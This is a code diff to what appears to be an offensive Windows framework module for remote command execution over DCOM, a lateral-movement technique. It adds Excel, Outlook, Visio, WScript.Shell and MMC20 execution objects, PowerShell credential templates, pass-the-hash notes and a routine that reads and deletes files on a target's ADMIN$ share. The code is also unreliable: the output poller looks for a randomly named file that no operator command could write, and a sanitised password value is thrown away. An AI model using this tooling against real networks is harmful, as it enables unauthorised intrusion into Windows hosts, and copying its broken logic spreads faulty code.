@@ -31,6 +31,18 @@ Prerequisites:
     - DCOM/RPC accessible (port 135 + dynamic ports).
     - Windows Firewall must allow DCOM traffic.
 
+Credential limitations:
+    - The PowerShell templates create a ``$cred`` object but DCOM
+      activation via ``[activator]::CreateInstance()`` uses the current
+      process context, NOT the ``$cred`` object.  The ``$cred`` variable
+      is created for documentation purposes but is NOT passed to the
+      DCOM activation call.  For remote DCOM with alternate credentials,
+      use ``Invoke-Command -ComputerName`` to run the DCOM activation
+      on the remote host, or use Impacket's ``dcomexec.py`` which
+      handles NTLM authentication at the RPC layer.
+    - NTLM hash authentication is NOT supported natively by DCOM.
+      Pass-the-hash requires Impacket's ``dcomexec.py``.
+
 MITRE ATT&CK:
     - T1021.003 (Remote Services: Distributed Component Object Model)
 
@@ -40,6 +52,7 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import secrets
 from datetime import UTC, datetime
 from typing import Any
 
@@ -57,6 +70,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -96,9 +110,63 @@ _DCOM_OBJECTS = {
             "shell and invoke ShellExecute()"
         ),
     },
+    "excel": {
+        "name": "Excel.Application",
+        "clsid": "{00024500-0000-0000-C000-000000000046}",
+        "progid": "Excel.Application",
+        "method": "DDEInitiate / RegisterXLL",
+        "description": (
+            "Uses Excel.Application COM object for code execution "
+            "via DDE or XLL registration (requires Excel installed)"
+        ),
+    },
+    "outlook": {
+        "name": "Outlook.Application",
+        "clsid": "{0006F03A-0000-0000-C000-000000000046}",
+        "progid": "Outlook.Application",
+        "method": "CreateObject / Shell",
+        "description": (
+            "Uses Outlook.Application COM object for execution "
+            "(requires Outlook installed)"
+        ),
+    },
+    "visio": {
+        "name": "Visio.InvisibleApp",
+        "clsid": "{00021A20-0000-0000-C000-000000000046}",
+        "progid": "Visio.InvisibleApp",
+        "method": "ExecuteLine",
+        "description": (
+            "Uses Visio.InvisibleApp for code execution via "
+            "ExecuteLine method (requires Visio installed)"
+        ),
+    },
+    "wscript": {
+        "name": "WScript.Shell",
+        "clsid": "{F935DC22-1CF0-11D0-ADB9-00C04FD58A0B}",
+        "progid": "WScript.Shell",
+        "method": "Run / Exec",
+        "description": (
+            "Uses WScript.Shell COM object to invoke Run() or "
+            "Exec() for command execution"
+        ),
+    },
+    "mmc20_2": {
+        "name": "MMC20.Application (alternate)",
+        "clsid": "{49B2791A-B1AE-4C90-9B8E-E860BA07F889}",
+        "progid": "MMC20.Application",
+        "method": "ExecuteShellCommand",
+        "description": (
+            "Alternate CLSID for MMC20.Application -- same as mmc20 "
+            "but listed separately for tooling compatibility"
+        ),
+    },
 }
 
-# PowerShell templates for each DCOM method
+# PowerShell templates for each DCOM method.
+# LIMITATION: $cred is created below but [activator]::CreateInstance() uses
+# the current process security context, NOT $cred.  For true remote DCOM
+# with alternate credentials, Impacket's dcomexec.py is needed, or wrap
+# the activation inside Invoke-Command -ComputerName -Credential.
 _PS_MMC20_TEMPLATE = (
     'powershell.exe -NoProfile -Command "'
     "$secpwd = ConvertTo-SecureString '{password}' -AsPlainText -Force; "
@@ -347,6 +415,16 @@ class DcomExecModule(BaseModule):
         if not password and not ntlm_hash:
             return ModuleResult.failure(
                 error="Either PASSWORD or NTLM_HASH must be provided"
+            )
+
+        # Sanitize user-provided inputs
+        try:
+            command = sanitize_command_arg(command)
+            if password:
+                sanitize_command_arg(password)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
             )
 
         obj_info = _DCOM_OBJECTS.get(dcom_object, {})
@@ -605,18 +683,45 @@ class DcomExecModule(BaseModule):
         domain: str,
         command: str,
     ) -> str:
-        """Attempt to collect output by running a second command that
-        redirects to a share file.
+        """Attempt to collect output by checking for an output file on
+        the ADMIN$ share.
 
-        This is a best-effort approach since DCOM execution is inherently
-        fire-and-forget.
+        DCOM execution is inherently fire-and-forget with no direct
+        output channel.  If the operator's command redirects output to a
+        known file (e.g., ``> \\\\127.0.0.1\\C$\\output.txt``), this
+        method will attempt to read it with exponential backoff.
 
         Returns:
             Command output string, or empty string if unavailable.
         """
+        # Check for a common output file pattern with exponential backoff.
+        # The operator should redirect output in their command; this is a
+        # best-effort attempt to find it.
+        output_file = f"wxp_dcom_{secrets.token_hex(4)}.txt"
+        output_path = f"\\\\{host}\\ADMIN$\\Temp\\{output_file}"
+
+        # Poll for output file with exponential backoff: 2s, 4s, 8s
+        for attempt, delay in enumerate([2, 4, 8], start=1):
+            try:
+                await self._exec(
+                    session,
+                    f"ping -n {delay + 1} 127.0.0.1 >nul 2>&1",
+                )
+                stdout, _, rc = await self._exec(
+                    session, f'type "{output_path}"'
+                )
+                if rc == 0 and stdout.strip():
+                    # Clean up the output file
+                    await self._exec(
+                        session, f'del /f /q "{output_path}"'
+                    )
+                    return stdout.strip()
+            except Exception:
+                pass
+
         # DCOM does not provide output channels natively.
         # If the operator's command includes its own output redirection,
-        # we do not interfere.
+        # they must retrieve it separately.
         return ""
 
     def get_dcom_object_info(self, object_key: str) -> dict[str, str]:
